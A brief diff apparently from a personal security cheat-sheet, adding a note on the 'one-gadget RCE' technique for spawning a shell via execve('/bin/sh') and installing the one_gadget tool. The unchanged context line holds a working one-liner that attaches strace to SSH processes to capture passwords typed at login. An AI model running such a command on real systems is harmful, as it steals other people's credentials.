@@ -22,3 +22,8 @@ the stack.
 
 # How to see SSH password typed by someone logging in
 `ps aux | grep ssh | grep net | awk {' print $2'} | xargs -L1 strace -e write -p`
+
+# one-gadget RCE
+Create payload for `execve('/bin/sh', NULL, NULL);`
+
+`gem install one_gadget`
